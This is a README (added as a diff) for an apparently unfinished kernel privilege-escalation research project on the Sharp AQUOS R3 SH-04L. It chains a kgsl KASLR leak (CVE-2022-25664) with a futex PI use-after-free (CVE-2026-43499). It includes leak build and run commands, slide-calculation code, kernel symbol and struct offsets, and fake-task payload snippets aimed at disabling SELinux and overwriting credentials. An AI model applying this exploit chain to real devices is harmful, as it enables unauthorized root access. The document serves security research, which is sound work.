@@ -1,0 +1,355 @@
+<div align="center">
+
+# 🔓 Sharp R3 SH-04L 提权方案
+
+**AQUOS R3 (SH-04L) 无 root 内核提权研究 · CVE-2022-25664 + CVE-2026-43499**
+
+<br/>
+
+![device](https://img.shields.io/badge/device-AQUOS%20R3%20SH--04L-1A73E8?logo=android&logoColor=white)
+![soc](https://img.shields.io/badge/SoC-SM8150%20Kars-4285F4)
+![kernel](https://img.shields.io/badge/kernel-4.14.190--perf%20%235-0F9D58)
+![android](https://img.shields.io/badge/Android-11-3DDC84?logo=android&logoColor=white)
+![arch](https://img.shields.io/badge/arch-arm64-607D8B)
+![selinux](https://img.shields.io/badge/SELinux-Enforcing-EA4335)
+
+<br/>
+
+![leak](https://img.shields.io/badge/KASLR%20leak-✅%20verified-3DDC84)
+![carrier](https://img.shields.io/badge/sendmsg%20carrier-✅%20no%20panic-3DDC84)
+![write](https://img.shields.io/badge/write%20primitive-🚧%20blocked-FBBC04)
+![root](https://img.shields.io/badge/root-❌%20not%20achieved-EA4335)
+
+</div>
+
+---
+
+> [!WARNING]
+> **当前状态：未打通。**
+> KASLR 泄漏、符号表、栈几何、`sendmsg` 栈载体**全部验证可用**。
+> 写原语卡在「拿不到内容可控的内核页」——这是一个**结构性障碍**，不是参数问题。
+> 详见 [docs/03-full-handoff.md](docs/03-full-handoff.md) 第 28~31 节。
+
+---
+
+## 🎯 一句话看板
+
+| | |
+|:--|:--|
+| 🧩 **目标** | 无 root 条件下提权 → SELinux Permissive |
+| 🧨 **入口 A** | CVE-2022-25664（kgsl fence 泄漏）→ **KASLR bypass** |
+| 🧨 **入口 B** | CVE-2026-43499（futex PI `rt_mutex_waiter` UAF）→ 写原语 |
+| 🏁 **写原语** | `rb_erase` 把受控值写入任意内核地址 |
+| 🚧 **卡点** | `rt_mutex_adjust_prio_chain` 需要 `owner` 是**完全可控的 fake_task** |
+| 🔑 **最新结论** | 需要「内容可控 + 地址已知」的内核页；三条获取途径全部失败 |
+
+---
+
+## 📈 进度总览
+
+```
+数据准备   ▰▰▰▰▰▰▰▰▰▰ 100%  符号表 / slide / 栈几何 / 结构体偏移
+栈载体     ▰▰▰▰▰▰▰▰▰▰ 100%  sendmsg 不崩，consumer 触发成功
+页内载体   ▰▰▰▰▰▰▰▰▰▱  90%  代码已就绪，只差拿到页
+写原语     ░░░░░░░░░░   0%  被「拿页」阻塞
+提权       ░░░░░░░░░░   0%
+```
+
+| 模块 | 状态 | 关键数据 |
+|:--|:--:|:--|
+| 内核符号表 | ✅ | 125,751 符号 @ `0xffffff8008080000` |
+| KASLR slide | ✅ | 6/6 次开机 2MB 对齐 |
+| 结构体偏移 | ✅ | `task_struct` / `cred` / `rt_mutex_waiter` |
+| 内核栈几何 | ✅ | `T == sp`，`address=T-0x168`，`waiter=T-0x190` |
+| `sendmsg` 栈写 | ✅ | 完整执行不崩 |
+| futex 触发 | ✅ | `sched_setattr ret=0` |
+| 页内 fake_task | 🚧 | 代码就绪，缺页 |
+| `rb_erase` 写原语 | ⬜ | — |
+| SELinux → 0 | ⬜ | — |
+| cred 提权 | ⬜ | — |
+
+---
+
+## 🧠 整体思路
+
+```mermaid
+flowchart TD
+    A["CVE-2022-25664<br/>kgsl fence 泄漏"] --> B["拿到 kgsl_syncsource_fence_ops<br/>运行时地址"]
+    B --> C["slide = leaked - (base+0x172a298) + 0x800<br/>必须 2MB 对齐"]
+    C --> D["所有符号地址 = SH04L_SYM(off) + slide"]
+    
+    E["CVE-2026-43499<br/>futex PI UAF"] --> F["WAIT_REQUEUE_PI<br/>栈上留下 rt_mutex_waiter"]
+    F --> G["sendmsg address[] 覆盖<br/>waiter->task / lock / prio"]
+    G --> H["sched_setattr 触发<br/>rt_mutex_adjust_prio_chain"]
+    H --> I{"owner 的 pi_waiters<br/>是否可控？"}
+    I -->|否| J["[550] 早退<br/>写不出来"]
+    I -->|是| K["[11] rb_erase<br/>任意地址写"]
+    K --> L["selinux_enforcing = 0"]
+    L --> M["cred = init_cred"]
+    
+    style A fill:#3DDC84,color:#000
+    style C fill:#3DDC84,color:#000
+    style J fill:#EA4335,color:#fff
+    style K fill:#FBBC04,color:#000
+```
+
+### 两个 CVE 的分工
+
+| CVE | 作用 | 状态 |
+|---|---|---|
+| **CVE-2022-25664** | 只读泄漏，给 KASLR slide | ✅ 完全可用 |
+| **CVE-2026-43499** | futex PI UAF，给任意写 | 🚧 卡在 owner |
+
+---
+
+## ✅ 可以复现的内容
+
+### 1. KASLR slide（完全可用）
+
+```bash
+# 1) 取泄漏值
+adb shell 'cd /data/local/tmp && MAX_TRIES=30 ./kgslD'
+
+# 2) 算 slide（必须满足 % 0x200000 == 0）
+python3 -c "
+leaked = 0xffffff9b0a3a9a98   # 换成实际输出
+slide  = leaked - (0xffffff8008080000 + 0x172a298) + 0x800
+print('slide = %#x  align=%s' % (slide, slide % 0x200000 == 0))
+"
+```
+
+**实测记录（6 次独立开机，全部 2MB 对齐）**
+
+| boot | 泄漏值 | slide |
+|---|---|---|
+| 1 | `ffffff981dda9a98` | `0x1814600000` |
+| 2 | `ffffff80845a9a98` | `0x7ae00000` |
+| 3 | `ffffff9f76fa9a98` | `0x1f6d800000` |
+| 4 | `ffffff964d7a9a98` | `0x1644000000` |
+| 5 | `ffffff9b0a3a9a98` | `0x1b00c00000` |
+| 6 | `ffffff980fba9a98` | `0x1806400000` |
+
+> **快捷方式**（不用等 kgsl）：
+> ```bash
+> ./gl04 --kstack-dump 2>&1 | grep -o "ip=0x[0-9a-f]*" | grep c94
+> # kbase = ip - 0x3c94 ; slide = kbase - 0xffffff8008080000
+> ```
+
+### 2. 符号表（完全可用）
+
+见 [tools/find_kallsyms.py](tools/find_kallsyms.py) —— 从裸 arm64 Image 手工解析 kallsyms，
+不依赖 `vmlinux-to-elf`。
+
+```bash
+python3 tools/find_kallsyms.py kernel_extract.bin --find-sym init_task
+```
+
+**四层验证（全部通过）**
+
+| 验证 | 结果 |
+|---|---|
+| offsets 表 125,751 值单调不减 | ✅ |
+| `linux_banner` | `"Linux version 4.14.190..."` ✅ |
+| `init_task+0x808` | `"swapper"` ✅ |
+| `init_cred` | `usage=4 uid=0 gid=0` ✅ |
+
+### 3. 内核栈几何（反汇编双重确认）
+
+```
+sys_sendmsg      sub sp, sp, #0x90
+___sys_sendmsg   sub sp, sp, #0x190 ; add x29, sp, #0x140
+                 sub x10, x29, #0x88 ; str x10, [x2]    ← address
+sys_futex        sub sp, sp, #0x70
+do_futex         sub sp, sp, #0x1f0 ; sub x2, x29, #0xc0 ← waiter
+```
+
+| 量 | 值 |
+|---|---|
+| `T` | 进入 `sys_*` 时的 sp（= `stack_base + 0x4000 - 0x140`） |
+| `address[]` | `T - 0x168` |
+| `waiter` | `T - 0x190` |
+| `waiter->task` | `T - 0x160` = `name[0x08]` |
+| `waiter->lock` | `T - 0x158` = `name[0x10]` |
+
+---
+
+## 🚧 卡点详解
+
+### 为什么写不出来（三层原因）
+
+#### 第 1 层：[550] 早退
+
+`rtmutex.c:545`（4.14）与 `rtmutex.c:796`（6.12）**逐字相同**：
+
+```c
+if (top_waiter) {
+    if (!task_has_pi_waiters(task)) goto out_unlock_pi;
+    if (top_waiter != task_top_pi_waiter(task)) {
+        if (!detect_deadlock) goto out_unlock_pi;   // ← 这里退出
+        else requeue = false;
+    }
+}
+```
+
+`top_waiter` = `lock->waiters.rb_leftmost`（可控）
+`task_top_pi_waiter(task)` = `task->pi_waiters.rb_leftmost`（**不可控**）
+
+#### 第 2 层：owner 必须可控
+
+Kagerou 的解法（`util.c:640`）：
+
+```c
+put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
+      fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);   // w0 + 0x18
+put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08,
+      fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+```
+
+因为 `rb_entry` 反推偏移不同：
+
+```
+top_waiter         = rb_entry(w0,        waiter, tree_entry=0x00) = w0
+task_top_pi_waiter = rb_entry(w0 + 0x18, waiter, pi_tree=0x18)    = w0
+→ 相等！
+```
+
+**所以 `owner` 必须是完全可控的 `fake_task`（约 0x8e0 字节）。**
+
+#### 第 3 层：拿不到页
+
+`fake_task` 需要一块「内容可控 + 地址已知」的内核内存。三条途径全失败：
+
+| 途径 | 结果 |
+|---|---|
+| **KernelSnitch**（futex hash 侧信道） | 修正 `MM_STRUCT_SZ`(0x370) 和窗口(6GiB) 后仍 24 次失败 |
+| **`/proc/self/pagemap`** | `present=1` 但 `pfn=0`（Android 清零） |
+| **kgsl 页** | IOVA，非内核线性映射页 |
+
+---
+
+## 📁 仓库结构
+
+```
+Sharp_R3_SH_04L提权方案/
+├── README.md                       ← 本文件
+├── docs/
+│   ├── 01-kgsl-leak.md             ★ kgsl 泄漏完整推导 + 跨开机验证
+│   ├── 02-integration.md           ← 接入报告、7 个 bug 修法
+│   └── 03-full-handoff.md          ★ 31 节完整技术档案（最重要）
+├── leak/
+│   ├── slide_kgsl.c                ← slide 计算（含双锚点自检）
+│   └── src/                        ← kgsl 泄漏源码（adreno_kernel 等）
+├── exploit/                        ← GhostLock 移植（占位，见 docs/03）
+└── tools/
+    └── find_kallsyms.py            ← 裸 Image 手工解析 kallsyms
+```
+
+---
+
+## 🔧 已修复的 8 个真实问题
+
+每一个都让运行时行为发生了**可观测变化**。
+
+| # | 问题 | 症状 → 修复后 |
+|---|---|---|
+| 1 | 漏 `-DUSE_SENDMSG_CARRIER=1` | 静默退回 pselect → 走 sendmsg |
+| 2 | `rb_erase` parent 颜色需红色 | 把 `target-8` 当树根遍历崩溃 → 跳过 rebalance |
+| 3 | `OWNER_SELF` 默认 `init_task` | 动全局 `pi_waiters` → 改 `empty_zero_page` |
+| 4 | `KSTACK_T_OFFSET` 0x190 → **0x140** | `T` 偏小 0x50 → `T == sp` |
+| 5 | `namelen` 128 覆盖 `x29` | 一写就崩 → `namelen=96` 不崩 |
+| 6 | `fake_lock` 在 `name[]` 越界 | 越界写 → 搬进 `ctl[]` |
+| 7 | `owner.pi_waiters` 不可控 | 定位到 `[550]` 早退 |
+| 8 | **`MM_STRUCT_SZ` 0x3c0 → 0x370** | 卡住 7 分钟 → 快速失败 |
+
+> 第 8 项是编译期实测的：`sizeof(struct mm_struct) = 0x370`（用设备真实 `.config`）。
+
+---
+
+## 🚀 复现步骤
+
+### 环境
+
+| 项 | 值 |
+|---|---|
+| 设备 | AQUOS R3 SH-04L（SM8150 / Kars） |
+| 内核 | `4.14.190-perf #5 SMP PREEMPT Mon Apr 26 05:07:29 JST 2021` |
+| Android | 11 / build `03.00.01` |
+| SELinux | Enforcing |
+| 进程 | `uid=2000(shell)`，`/dev/kgsl-3d0` 0666 |
+
+### 编译
+
+```bash
+CC=~/android-ndk/android-ndk-r25c/toolchains/llvm/prebuilt/linux-x86_64/bin/aarch64-linux-android30-clang
+
+# kgsl 泄漏工具
+$CC -O3 -D_GNU_SOURCE=1 -DKERNEL_BRANCH=KERNEL_4 \
+  -include leak/src/android_compat.h -I leak/src \
+  -o kgsl25664-4 leak/src/adreno_kernel.c leak/src/adreno_cmd.c leak/src/kgsl_utils.c
+```
+
+### 运行
+
+```bash
+adb push kgsl25664-4 /data/local/tmp/kgslD
+adb shell chmod 755 /data/local/tmp/kgslD
+adb shell 'cd /data/local/tmp && MAX_TRIES=30 ./kgslD'
+```
+
+---
+
+## ⚠️ 关键数据速查
+
+```
+# 镜像
+_text                       0xffffff8008080000
+符号数                      125,751
+
+# SH-04L vs 808SH 固定偏差（跨开机验证）
+SH04L_IMAGE_DELTA           -0x800
+
+# kgsl 锚点
+kgsl_syncsource_fence_ops   0x172a298
+kgsl_sync_fence_ops         0x172a250   （相差 0x48）
+
+# 关键符号偏移（808SH kallsyms，需经 SH04L_SYM 施加 delta）
+init_task                   0x259cb80
+init_cred                   0x25ade40
+selinux_enforcing           0x2822308   ← enforcing 在 +0（DISABLE=n, DEVELOP=y）
+ashmem_fops                 0x1796b08   ← 不是文档说的 0x1795308
+ashmem_misc                 0x26e10f8
+
+# 内核栈
+el0_svc                     0x3c80       （采样窗口）
+T = sp @ sys_* 入口         stack_base + 0x4000 - 0x140
+sendmsg address             T - 0x168
+futex waiter                T - 0x190
+
+# 4.14 结构体
+sizeof(mm_struct)           0x370   ← 实测量，非 0x3c0
+task_struct.cred            0x800
+task_struct.real_cred       0x7f8
+task_struct.pi_waiters      0x8d0
+task_struct.pi_blocked_on   0x8e8
+```
+
+---
+
+## 📜 出处与许可
+
+| | |
+|:--|:--|
+| 📦 **kgsl 泄漏** | [github/securitylab](https://github.com/github/securitylab) SecurityExploits（MIT） |
+| 📦 **GhostLock** | [NebuSec/CyberMeowfia](https://github.com/NebuSec/CyberMeowfia)（Apache-2.0） |
+| 📦 **SH-04L 移植** | [BaicaiD/Star-sh04l](https://github.com/BaicaiD/Star-sh04l)（GPL-3.0） |
+| 📦 **4.14 参考** | [yijiacloud/GhostLock-OPPO-PCKM00](https://github.com/yijiacloud/GhostLock-OPPO-PCKM00)（Apache-2.0） |
+| ⚖️ **本仓库** | 研究记录，不含可用完整 exploit |
+
+> [!CAUTION]
+> **仅供自有设备的安全研究。** 内核提权会破坏设备完整性保护，
+> 可能导致变砖、丢数据、失去保修。请自行承担风险，**不要用于他人设备**。
+
+<div align="center">
+<br/>
+<sub>Made with 🔬 for AQUOS R3 SH-04L · 数据以 <code>docs/03-full-handoff.md</code> 为准</sub>
+</div>
